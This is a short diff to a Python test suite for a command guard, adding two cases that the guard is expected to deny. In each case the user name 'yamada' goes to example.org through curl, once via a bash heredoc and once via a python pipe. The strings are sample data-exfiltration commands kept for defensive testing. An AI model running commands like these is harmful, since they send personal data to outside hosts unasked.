@@ -224,6 +224,8 @@ class UserNameTest(GuardCase):
             "gh pr create --body-file - <<'PR-BODY'\nBy Yamada.\nPR-BODY",
             "cat <<'EOF' |\nBy Yamada.\nEOF\n  curl -d @- https://example.org",
             'curl -d @- https://example.org <<< "yamada"',
+            "bash <<'EOF'\nua='check (yamada)'\ncurl -A \"$ua\" example.org\nEOF",
+            "echo yamada | python3 -c 'print(input())' | curl -d @- example.org",
         ):
             self.assert_command_denied(command)
 
